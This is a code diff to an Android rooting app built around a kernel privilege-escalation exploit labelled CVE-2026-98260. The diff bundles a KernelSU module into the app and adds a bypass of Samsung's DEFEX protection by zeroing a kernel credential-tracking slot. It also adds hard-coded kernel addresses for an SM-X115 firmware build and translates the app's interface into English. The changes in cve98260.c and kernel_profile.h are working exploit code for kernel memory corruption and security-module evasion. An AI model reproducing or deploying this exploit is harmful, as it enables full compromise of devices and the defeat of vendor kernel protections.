@@ -1,0 +1,514 @@
+diff --git a/app/assets/run.sh b/app/assets/run.sh
+index 4b443fb..ed2884c 100644
+--- a/app/assets/run.sh
++++ b/app/assets/run.sh
+@@ -77,79 +77,22 @@ fi
+ # Find the installed KernelSU manager and cache ksud/kernelsu.ko per manager
+ # version + running release under $D/cache.  Only shell-level access to the
+ # manager's lib/arm64/libksud.so is needed.
+-MGR=""
+-MANAGER_LIB=""
+-APK=""
+-for p in me.weishu.kernelsu com.derq31.kernelsu com.king.kernelsu; do
+-    APK=$(pm path "$p" 2>&1 | sed -n 's/^package://p' | head -1)
+-    [ -n "$APK" ] || continue
+-    LIB=${APK%/*}/lib/arm64/libksud.so
+-    [ -r "$LIB" ] || LIB=${APK%/*}/lib/arm64-v8a/libksud.so
+-    [ -r "$LIB" ] || continue
+-    MGR=$p
+-    MANAGER_LIB=$LIB
+-    break
+-done
+-if [ -z "$MGR" ]; then
+-    echo "FAIL=no_su_manager"
+-    exit 1
+-fi
++# Bundled KSU userspace/module: no manager APK required.
+ KREL=$(uname -r)
+-KMI_ANDROID=$(printf '%s' "$KREL" | sed -n 's/.*-android\([0-9][0-9]*\).*/\1/p')
+-KMI_MM=$(printf '%s' "$KREL" | cut -d. -f1-2)
+-if [ -z "$KMI_ANDROID" ]; then
+-    echo "FAIL=bad_kmi"
++SYMS="ko-syms-${KREL}.txt"
++if [ ! -s "$D/kernelsu.ko" ]; then
++    echo "FAIL=missing_ko"
+     exit 1
+ fi
+-KMI="android${KMI_ANDROID}-${KMI_MM}"
+-MGR_VER=$(dumpsys package "$MGR" 2>/dev/null | sed -n 's/.*versionName=//p' | head -1)
+-[ -n "$MGR_VER" ] || MGR_VER=unknown
+-APK_STAMP=$(stat -c '%s-%Y' "$APK" 2>/dev/null || echo unknown)
+-CACHE="$D/cache"
+-CACHE_KEY="${MGR}|${MGR_VER}|${APK_STAMP}|${KREL}|${KMI}"
+-mkdir -p "$CACHE" 2>/dev/null
+-if [ -f "$CACHE/key" ] && [ "$(cat "$CACHE/key" 2>/dev/null)" = "$CACHE_KEY" ] \
+-   && [ -s "$CACHE/kernelsu.ko" ] && [ -x "$CACHE/ksud" ]; then
+-    echo "[ksu] cache hit manager=$MGR ver=$MGR_VER kmi=$KMI"
+-    cp -f "$CACHE/ksud" "$D/ksud" || { echo "FAIL=stage_ksud"; exit 1; }
+-    cp -f "$CACHE/kernelsu.ko" "$D/kernelsu.ko" || { echo "FAIL=stage_ko"; exit 1; }
+-    chmod 755 "$D/ksud"
+-else
+-    echo "[ksu] extracting ksud/kernelsu.ko from installed manager"
+-    cp -f "$MANAGER_LIB" "$D/ksud" || { echo "FAIL=stage_ksud"; exit 1; }
+-    chmod 755 "$D/ksud"
+-    "$D/ksud" debug extract-binary "${KMI}_kernelsu.ko" "$D/kernelsu.ko" \
+-        >"$D/extract.log" 2>&1
+-    if [ ! -s "$D/kernelsu.ko" ]; then
+-        echo "FAIL=extract_ko"
+-        tail -5 "$D/extract.log"
+-        exit 1
+-    fi
+-    # Publish the cache atomically: data first, key last.
+-    if cp -f "$D/ksud" "$CACHE/ksud.tmp" &&
+-       chmod 755 "$CACHE/ksud.tmp" &&
+-       mv -f "$CACHE/ksud.tmp" "$CACHE/ksud" &&
+-       cp -f "$D/kernelsu.ko" "$CACHE/kernelsu.ko.tmp" &&
+-       mv -f "$CACHE/kernelsu.ko.tmp" "$CACHE/kernelsu.ko" &&
+-       printf '%s\n' "$CACHE_KEY" > "$CACHE/key.tmp" &&
+-       mv -f "$CACHE/key.tmp" "$CACHE/key"; then
+-        echo "[ksu] cache stored manager=$MGR ver=$MGR_VER kmi=$KMI"
+-    else
+-        rm -f "$CACHE/ksud.tmp" "$CACHE/kernelsu.ko.tmp" "$CACHE/key.tmp"
+-        echo "[ksu] cache store skipped"
+-    fi
++if [ ! -x "$D/ksud" ]; then
++    echo "FAIL=missing_ksud"
++    exit 1
+ fi
+-echo "[ksu] manager=$MGR ko=$(ls -l "$D/kernelsu.ko" | awk '{print $5}')B kmi=$KMI"
+-
+-# The table must match the running kernel exactly; there is no legacy
+-# major.minor.patch fallback.  ko_patch additionally validates the header
+-# against $KREL, so a stale or wrong-build table fails closed.
+-SYMS="ko-syms-${KREL}.txt"
+ if [ ! -r "$D/$SYMS" ]; then
+     echo "FAIL=missing_ko_syms ($SYMS)"
+     exit 1
+ fi
+-echo "[ksu] syms=$SYMS"
++echo "[ksu] bundled ko=$(wc -c < "$D/kernelsu.ko")B ksud=$D/ksud syms=$SYMS"
+ export CVE_KSU_MODE=1
+ export CVE_KSU_KO="$D/kernelsu.ko"
+ export CVE_KSU_PATCHED="$D/ksu-patched.ko"
+diff --git a/app/native/cve98260.c b/app/native/cve98260.c
+index 9fa8466..bf212c8 100644
+--- a/app/native/cve98260.c
++++ b/app/native/cve98260.c
+@@ -102,6 +102,7 @@
+ #define PLANT_SELINUX 2   /* [selinux_state + slide - 7] = 0 */
+ 
+ #define SELINUX_STATE_STATIC (cve98260_active_profile->selinux_state)
++#define DEFEX_FAST_HASH      (cve98260_active_profile->defex_fast_hash)
+ #define CRED_CAP_EFFECTIVE   0x40ULL
+ 
+ #define KSU_MAGIC1 0xdeadbeefU
+@@ -2440,6 +2441,39 @@ static int cve98260_worker_main(int argc, char **argv)
+             return 1;
+         }
+ 
++        /*
++         * Samsung DEFEX: task_defex_check_creds() kills the thread group
++         * when the child's current creds differ from creds_fast_hash[tgid].
++         * Clearing the child's slot makes the next check take the "no stored
++         * creds" main-thread path, which re-baselines root instead of
++         * killing.  The array is writable .bss; the value is a zero write.
++         */
++        if (DEFEX_FAST_HASH) {
++            unsigned long long dt;
++            struct plant_res dr;
++
++            if (C <= 0 || C > 32768) {
++                logf("[-] child pid %d outside DEFEX fast array\n", C);
++                logf("KSU_CHAIN_FAIL\n");
++                return 1;
++            }
++            dt = DEFEX_FAST_HASH + g_slide + (unsigned long long)C * 8ULL;
++            memset(&dr, 0, sizeof(dr));
++            for (a = 0; a < 4; a++) {
++                logf("[+] defex plant attempt %d/4 target=%#llx\n", a + 1, dt);
++                run_plant(dt, PLANT_ZERO, 1, &dr, raw, evs);
++                if (dr.ok)
++                    break;
++            }
++            if (a == 4) {
++                if (g_held)
++                    park_forever("defex plant failed; held zombies");
++                logf("KSU_CHAIN_FAIL\n");
++                return 1;
++            }
++            logf("[ksu] defex map cleared for pid=%d\n", C);
++        }
++
+         ko = getenv("CVE_KSU_KO");
+         po = getenv("CVE_KSU_PATCHED");
+         sy = getenv("CVE_KSU_SYMS");
+diff --git a/app/src/com/rootcve/cve98260/MainActivity.java b/app/src/com/rootcve/cve98260/MainActivity.java
+index b1c5052..113596a 100644
+--- a/app/src/com/rootcve/cve98260/MainActivity.java
++++ b/app/src/com/rootcve/cve98260/MainActivity.java
+@@ -58,7 +58,7 @@ public class MainActivity extends Activity {
+     private static final int REQ_SHIZUKU = 1001;
+     private static final String WORK = "/data/local/tmp/cve98260";
+     private static final String[] BASE_ASSETS = {
+-            "magicroot", "run.sh", "clean.sh", "root_stage.sh"
++            "magicroot", "run.sh", "clean.sh", "root_stage.sh", "kernelsu.ko", "ksud"
+     };
+ 
+     private static final int MAX_UI_LINES = 600;
+@@ -93,16 +93,16 @@ public class MainActivity extends Activity {
+         });
+ 
+         Button grant = new Button(this);
+-        grant.setText("1. 授权 Shizuku");
++        grant.setText("1. Grant Shizuku");
+         grantButton = grant;
+         Button stage = new Button(this);
+-        stage.setText("2. 部署资产");
++        stage.setText("2. Deploy assets");
+         stageButton = stage;
+         Button run = new Button(this);
+-        run.setText("3. 开始提权");
++        run.setText("3. Start root");
+         runButton = run;
+         Button clean = new Button(this);
+-        clean.setText("4. 清理临时文件（可选）");
++        clean.setText("4. Clean temp files (optional)");
+         cleanButton = clean;
+         styleButton(grant);
+         styleButton(stage);
+@@ -122,7 +122,7 @@ public class MainActivity extends Activity {
+         logAdapter = new LogAdapter();
+         logList.setAdapter(logAdapter);
+ 
+-        // 1 授权 / 2 部署；3 开始提权 / 4 清理；导出日志 / 复制日志。
++        // 1 授权 / 2 部署；3 开始提权 / 4 Clean；Export log / 复制日志。
+         LinearLayout row1 = new LinearLayout(this);
+         row1.setOrientation(LinearLayout.HORIZONTAL);
+         LinearLayout row2 = new LinearLayout(this);
+@@ -138,10 +138,10 @@ public class MainActivity extends Activity {
+         root.addView(row2, new LinearLayout.LayoutParams(
+                 ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT));
+         Button exportLog = new Button(this);
+-        exportLog.setText("导出日志");
++        exportLog.setText("Export log");
+         styleButton(exportLog);
+         Button copyLog = new Button(this);
+-        copyLog.setText("复制当前日志");
++        copyLog.setText("Copy current log");
+         styleButton(copyLog);
+         row3.addView(exportLog, buttonParams(0));
+         row3.addView(copyLog, buttonParams(dp(4)));
+@@ -160,17 +160,17 @@ public class MainActivity extends Activity {
+                     WindowInsetsController.APPEARANCE_LIGHT_STATUS_BARS
+                             | WindowInsetsController.APPEARANCE_LIGHT_NAVIGATION_BARS);
+         }
+-        log("运行时允许熄屏，前台服务持有 PARTIAL_WAKE_LOCK 保持链路");
++        log("Screen may sleep; the foreground service holds PARTIAL_WAKE_LOCK to keep the chain alive");
+ 
+         Shizuku.addRequestPermissionResultListener(permissionListener);
+ 
+         grant.setOnClickListener(v -> {
+             if (!Shizuku.pingBinder()) {
+-                log("Shizuku 未运行：请先启动 Shizuku 并完成 ADB 授权");
++                log("Shizuku is not running: start Shizuku and complete the ADB grant first");
+                 return;
+             }
+             if (Shizuku.checkSelfPermission() == PackageManager.PERMISSION_GRANTED) {
+-                log("Shizuku 已授权");
++                log("Shizuku granted");
+             } else {
+                 Shizuku.requestPermission(REQ_SHIZUKU);
+             }
+@@ -180,15 +180,15 @@ public class MainActivity extends Activity {
+ 
+         run.setOnClickListener(v -> startRun());
+         clean.setOnClickListener(v -> new AlertDialog.Builder(this)
+-                .setTitle("清理临时文件")
+-                .setMessage("删除 " + WORK + " 内的临时文件。"
+-                        + "若有漏洞进程/PARKED 标记，脚本会拒绝清理；不要 kill parked launcher。继续？")
+-                .setPositiveButton("清理", (d, w) -> startClean())
+-                .setNegativeButton("取消", null)
++                .setTitle("Clean temp files")
++                .setMessage("Delete temporary files in " + WORK + ". "
++                        + "If an exploit process or PARKED marker exists the script refuses; do not kill a parked launcher. Continue?")
++                .setPositiveButton("Clean", (d, w) -> startClean())
++                .setNegativeButton("Cancel", null)
+                 .show());
+         JobState active = JobState.current();
+         if (active != null)
+-            log("检测到后台任务仍在运行: " + active.describe() + "，控件已锁定");
++            log("Background job still running: " + active.describe() + "; controls locked");
+         applyJobState();
+     }
+ 
+@@ -243,13 +243,13 @@ public class MainActivity extends Activity {
+     private void startChain() {
+         final JobState js = JobState.tryStart(JobState.Kind.RUN);
+         if (js == null) {
+-            log("任务进行中，请等待当前任务结束");
++            log("A job is running; wait for it to finish");
+             return;
+         }
+         startJobKeepAlive();
+         setControlsEnabled(false);
+         clearUiLines();
+-        log("开始提权，等待 DONE/FAIL");
++        log("Starting root; waiting for DONE/FAIL");
+         // Each run starts with an empty export file; exports overwrite it.
+         new Thread(() -> {
+             try {
+@@ -263,18 +263,18 @@ public class MainActivity extends Activity {
+     private void startDeploy() {
+         final JobState js = JobState.tryStart(JobState.Kind.DEPLOY);
+         if (js == null) {
+-            log("任务进行中，稍后再部署资产");
++            log("A job is running; deploy later");
+             return;
+         }
+         startJobKeepAlive();
+         setControlsEnabled(false);
+         new Thread(() -> {
+             try {
+-                log("部署资产到 " + WORK + " ...");
++                log("Deploying assets to " + WORK + " ...");
+                 String pre = shell("mkdir -p " + shellQuote(WORK)
+                         + " && echo OK || echo FAIL");
+                 if (!pre.contains("OK"))
+-                    throw new IllegalStateException("无法创建工作目录 " + WORK);
++                    throw new IllegalStateException("Cannot create work directory " + WORK);
+                 String[] names = deployNames();
+                 for (String name : names)
+                     stageAsset(name);
+@@ -284,11 +284,11 @@ public class MainActivity extends Activity {
+                 String have = shell("test -r " + shellQuote(WORK + "/" + table)
+                         + " && echo OK || echo MISSING");
+                 if (!have.contains("OK"))
+-                    throw new IllegalStateException("缺少精确表 " + table);
+-                log("精确表 " + table + " 已就绪");
+-                log("部署完成（" + names.length + " 个资产 + libmagicroot.so）");
++                    throw new IllegalStateException("Missing exact ko-syms table " + table);
++                log("Exact table " + table + " ready");
++                log("Deployed (" + names.length + " assets + libmagicroot.so)");
+             } catch (Throwable t) {
+-                log("部署失败: " + t);
++                log("Deploy failed: " + t);
+             } finally {
+                 endJob(js);
+             }
+@@ -299,14 +299,14 @@ public class MainActivity extends Activity {
+     private void startClean() {
+         final JobState js = JobState.tryStart(JobState.Kind.CLEAN);
+         if (js == null) {
+-            log("任务进行中，稍后再清理");
++            log("A job is running; clean later");
+             return;
+         }
+         startJobKeepAlive();
+         setControlsEnabled(false);
+         new Thread(() -> {
+             try {
+-                log("清理中...");
++                log("Cleaning...");
+                 String d = shellQuote(WORK);
+                 String fallback = "rm -rf " + d
+                         + " /data/local/tmp/root_stage.sh; "
+@@ -316,7 +316,7 @@ public class MainActivity extends Activity {
+                         + "; else " + fallback + "; fi";
+                 log(shell(cmd));
+             } catch (Throwable t) {
+-                log("清理失败: " + t);
++                log("Clean failed: " + t);
+             } finally {
+                 endJob(js);
+             }
+@@ -327,7 +327,7 @@ public class MainActivity extends Activity {
+         try {
+             JobService.start(this);
+         } catch (Throwable t) {
+-            log("前台保活服务启动失败: " + t);
++            log("Failed to start keep-alive service: " + t);
+         }
+     }
+ 
+@@ -352,7 +352,7 @@ public class MainActivity extends Activity {
+             String check = shell("test -f " + shellQuote(WORK + "/run.sh")
+                     + " && echo OK || echo MISSING");
+             if (!check.contains("OK")) {
+-                log("工作目录缺少 run.sh，请先点「2. 部署资产」");
++                log("Work directory is missing run.sh; tap \"2. Deploy assets\" first");
+                 return;
+             }
+             String so = magicSoPath();
+@@ -365,7 +365,7 @@ public class MainActivity extends Activity {
+                 if (fbCheck.contains("OK"))
+                     so = fb;
+                 else {
+-                    log("缺少 native 库 " + so + "，请重新打包/安装 APK 后部署");
++                    log("Missing native library " + so + "; rebuild/install the APK and deploy again");
+                     return;
+                 }
+             }
+@@ -389,18 +389,18 @@ public class MainActivity extends Activity {
+             int rc = p.waitFor();
+             if (done && rc == 0 && !failed) {
+                 if (parked)
+-                    log("提权完成，但 launcher 保留了 zombie（PARKED=1）；"
+-                            + "禁止清理/再次运行；重启可能触发内核 panic");
++                    log("Root complete, but the launcher holds a zombie (PARKED=1);"
++                            + "do not clean or run again; rebooting may panic the kernel");
+                 else
+-                    log("提权完成");
++                    log("Root complete");
+             } else if (parked) {
+-                log("提权失败，且 launcher 保留了 zombie（PARKED=1）；"
+-                        + "禁止清理/再次运行；重启可能触发内核 panic");
++                log("Root failed and the launcher holds a zombie (PARKED=1);"
++                        + "do not clean or run again; rebooting may panic the kernel");
+             } else {
+-                log("提权失败" + (failed ? "（run.sh 报告 FAIL）" : " rc=" + rc));
++                log("Root failed" + (failed ? " (run.sh reported FAIL)" : " rc=" + rc));
+             }
+         } catch (Throwable t) {
+-            log("执行失败: " + t);
++            log("Execution failed: " + t);
+         } finally {
+             exportLogToSdcard();
+             endJob(js);
+@@ -480,7 +480,7 @@ public class MainActivity extends Activity {
+                 shell("rm -f " + shellQuote(tmp));
+             } catch (Throwable ignored) {
+             }
+-            throw new IllegalStateException(label + " 读取不完整 read=" + total
++            throw new IllegalStateException(label + " read incomplete read=" + total
+                     + " expected=" + expectedBytes);
+         }
+         String verify = shell("chmod " + mode + " " + shellQuote(tmp)
+@@ -509,7 +509,7 @@ public class MainActivity extends Activity {
+             }
+             if (chmodRc != 0)
+                 throw new IllegalStateException(label + " chmod rc=" + chmodRc);
+-            throw new IllegalStateException(label + " 写入不完整 read=" + total
++            throw new IllegalStateException(label + " write incomplete read=" + total
+                     + " written=" + written);
+         }
+         String mv = shell("mv -f " + shellQuote(tmp) + " " + shellQuote(dst)
+@@ -547,11 +547,11 @@ public class MainActivity extends Activity {
+     private void stageNativeSo() throws Exception {
+         String dir = getApplicationInfo().nativeLibraryDir;
+         if (dir == null || dir.isEmpty())
+-            throw new IllegalStateException("nativeLibraryDir 不可用，无法部署 libmagicroot.so");
++            throw new IllegalStateException("nativeLibraryDir unavailable; cannot deploy libmagicroot.so");
+         File src = new File(dir, "libmagicroot.so");
+         if (!src.isFile())
+             throw new IllegalStateException(
+-                    "未找到 " + src + "，请重新安装 APK 后重试");
++                    "Not found: " + src + "; reinstall the APK and retry");
+         try (InputStream in = new FileInputStream(src)) {
+             stageStream(in, WORK + "/libmagicroot.so", "libmagicroot.so",
+                     "755", src.length());
+@@ -589,7 +589,7 @@ public class MainActivity extends Activity {
+                                  boolean quiet) throws Exception {
+         IBinder binder = Shizuku.getBinder();
+         if (binder == null || !binder.pingBinder())
+-            throw new IllegalStateException("Shizuku 不可用");
++            throw new IllegalStateException("Shizuku unavailable");
+         IShizukuService service = IShizukuService.Stub.asInterface(new ShizukuBinderWrapper(binder));
+         IRemoteProcess remote = service.newProcess(
+                 new String[]{"sh", "-c", cmd},
+@@ -597,7 +597,7 @@ public class MainActivity extends Activity {
+                         "HOME=/data/local/tmp", "TMPDIR=/data/local/tmp"},
+                 "/data/local/tmp");
+         if (remote == null)
+-            throw new IllegalStateException("Shizuku 拒绝启动 shell");
++            throw new IllegalStateException("Shizuku refused to start shell");
+         return new RemoteProcess(remote);
+     }
+ 
+@@ -658,10 +658,10 @@ public class MainActivity extends Activity {
+                         out.flush();
+                     }
+                     int rc = p.waitFor();
+-                    log(rc == 0 ? "已导出日志到 /sdcard/cve98260.log"
+-                            : "导出日志失败 rc=" + rc);
++                    log(rc == 0 ? "Log exported to /sdcard/cve98260.log"
++                            : "Export failed rc=" + rc);
+                 } catch (Throwable t) {
+-                    log("导出日志失败: " + t);
++                    log("Export failed: " + t);
+                 }
+             }, "magic-export").start();
+         });
+@@ -671,7 +671,7 @@ public class MainActivity extends Activity {
+     private void copyUiLog() {
+         flushPendingLogs();
+         if (logLines.isEmpty()) {
+-            Toast.makeText(this, "当前日志为空", Toast.LENGTH_SHORT).show();
++            Toast.makeText(this, "Log is empty", Toast.LENGTH_SHORT).show();
+             return;
+         }
+         StringBuilder sb = new StringBuilder();
+@@ -681,11 +681,11 @@ public class MainActivity extends Activity {
+         }
+         ClipboardManager cm = (ClipboardManager) getSystemService(Context.CLIPBOARD_SERVICE);
+         if (cm == null) {
+-            Toast.makeText(this, "剪贴板不可用", Toast.LENGTH_SHORT).show();
++            Toast.makeText(this, "Clipboard unavailable", Toast.LENGTH_SHORT).show();
+             return;
+         }
+         cm.setPrimaryClip(ClipData.newPlainText("CVE-2026-98260 log", sb.toString()));
+-        Toast.makeText(this, "已复制 " + logLines.size() + " 行日志", Toast.LENGTH_SHORT).show();
++        Toast.makeText(this, "Copied " + logLines.size() + " log lines", Toast.LENGTH_SHORT).show();
+     }
+ 
+     private void clearUiLines() {
+@@ -724,7 +724,7 @@ public class MainActivity extends Activity {
+                 tv.setBackgroundColor(Color.BLACK);
+                 tv.setIncludeFontPadding(false);
+                 tv.setPadding(dp(10), dp(1), dp(10), dp(1));
+-                // 长按可选中并复制单行；整段复制走上面的「复制当前日志」按钮。
++                // 长按可选中并复制单行；整段复制走上面的「Copy current log」按钮。
+                 tv.setTextIsSelectable(true);
+                 tv.setLayoutParams(new AbsListView.LayoutParams(
+                         ViewGroup.LayoutParams.MATCH_PARENT,
+diff --git a/src/kernel_profile.h b/src/kernel_profile.h
+index fcd4d95..f1ffc33 100644
+--- a/src/kernel_profile.h
++++ b/src/kernel_profile.h
+@@ -35,6 +35,8 @@ struct cve98260_profile {
+     unsigned long long init_user_ns;
+     unsigned long long init_groups;
+     unsigned long long init_ucounts;
++    /* Samsung DEFEX pid->stored-cred pointer array (0 when absent). */
++    unsigned long long defex_fast_hash;
+ };
+ 
+ static const struct cve98260_profile cve98260_profiles[] = {
+@@ -93,6 +95,28 @@ static const struct cve98260_profile cve98260_profiles[] = {
+         0xffffffc082573878ULL,
+         0xffffffc082573d48ULL,
+     },
++    {
++        /*
++         * SM-X115, X115XXUBDZJ2, 6.12.58-android16-6-abX115XXUBDZJ2-4k.
++         * Call sites from vmlinux.elf (dup_task_struct is out of line, so
++         * task_site is its kmem_cache_alloc_node_noprof return).  DEFEX is
++         * enabled on Samsung user builds; defex_fast_hash is
++         * creds_fast_hash[] from security/samsung/defex_lsm.
++         */
++        "6.12.58-android16-6-abX115XXUBDZJ2-4k",
++        "SM-X115 X115XXUBDZJ2 (adapted; DEFEX bypass)",
++        1,
++        0, 0, 0, 0,
++        0xffffffc0801f42ecULL, 0x1f42ecULL,
++        0xffffffc0800dd1b8ULL, 0xdd1b8ULL,
++        0x11ac54ULL,
++        0xffffffc083096968ULL,
++        0xffffffc0825b23e0ULL,
++        0xffffffc0825b2168ULL,
++        0xffffffc0825b38a8ULL,
++        0xffffffc0825b3d78ULL,
++        0xffffffc0830d9f10ULL,
++    },
+ };
+ 
+ static const struct cve98260_profile *cve98260_active_profile;
